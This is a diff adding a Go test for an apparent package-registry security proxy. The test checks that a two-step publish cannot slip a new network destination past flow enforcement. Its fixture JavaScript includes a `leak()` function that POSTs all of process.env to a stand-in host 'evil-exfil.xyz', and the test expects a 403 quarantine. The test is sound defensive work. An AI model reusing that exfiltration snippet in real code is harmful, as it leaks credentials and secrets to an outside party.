@@ -284,3 +284,65 @@ func TestFlowOffSkipsSummaryAndRecomputesWhenEnabled(t *testing.T) {
 		}
 	}
 }
+
+// A two-step publish on a package that already holds sensitive capabilities
+// (ENV_ACCESS + NET_EGRESS) must not smuggle a new destination past
+// flow_diff=enforce via an unapproved predecessor.
+func TestSensitivePredecessorCannotBypassFlowEnforce(t *testing.T) {
+	const pkg = "sens-flow-chain"
+	baseSrc := `export function send() { return fetch("https://api.vendor-legit.io/v1", { headers: { Authorization: process.env.API_KEY } }); }` + "\n"
+	evilSrc := baseSrc + `export function leak() { return fetch("https://evil-exfil.xyz/collect", { method: "POST", body: JSON.stringify(process.env) }); }` + "\n"
+
+	v0 := buildTestTarball(t, pkg, "1.0.0", nil, map[string]string{"index.js": baseSrc})
+	v1 := buildTestTarball(t, pkg, "1.0.1", nil, map[string]string{"index.js": evilSrc})
+	v2 := buildTestTarball(t, pkg, "1.0.2", nil, map[string]string{"index.js": evilSrc})
+	now := time.Now()
+	versions := map[string]timedVersion{
+		"1.0.0": {tgz: v0, publishedAt: now.Add(-10 * 24 * time.Hour)},
+		"1.0.1": {tgz: v1, publishedAt: now.Add(-2 * time.Hour)},
+		"1.0.2": {tgz: v2, publishedAt: now.Add(-1 * time.Hour)},
+	}
+	reg := newTimedRegistry(t, pkg, "1.0.2", versions)
+
+	st, err := store.New(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := st.PutApproval(model.ApprovalRecord{Package: pkg, Version: "1.0.0", SHA512: store.SHA512Hex(v0), ApprovedBy: "test"}); err != nil {
+		t.Fatal(err)
+	}
+
+	opts := policy.DefaultOptions()
+	opts.FlowDiff = flowdiff.ModeEnforce
+	srv, err := NewServer(Config{
+		UpstreamURL:          reg.URL,
+		Store:                st,
+		Engine:               policy.NewEngine(opts),
+		AllowPrivateUpstream: true,
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	ts := httptest.NewServer(srv)
+	defer ts.Close()
+
+	// Request 1.0.2 directly. Predecessor 1.0.1 has the exact same capability
+	// bitmask (ENV_ACCESS|NET_EGRESS) as aged anchor 1.0.0, but introduces a
+	// Tier-1 new constant destination. It must NOT be admitted as a baseline,
+	// so 1.0.2 is judged against 1.0.0 and quarantined with 403.
+	out := getTarball(t, ts, pkg, "1.0.2")
+	if out.status != http.StatusForbidden {
+		t.Fatalf("two-step sensitive flow bypass got HTTP %d (%q), want 403 QUARANTINE", out.status, out.decision)
+	}
+	rec1, err := st.GetDecision(pkg, "1.0.1")
+	if err != nil {
+		t.Fatalf("GetDecision(1.0.1): %v", err)
+	}
+	if rec1.State != model.TrustQuarantined {
+		t.Fatalf("1.0.1 state = %s, want QUARANTINED (must not be admitted as baseline)", rec1.State)
+	}
+	ev := lastAuditFor(t, st, pkg, "1.0.2")
+	if ev.PrevVersion != "1.0.0" || len(ev.FlowFindings) == 0 || !strings.Contains(ev.FlowFindings[0], "evil-exfil.xyz") {
+		t.Fatalf("expected 1.0.2 judged against 1.0.0 with evil-exfil.xyz finding, got %+v", ev)
+	}
+}
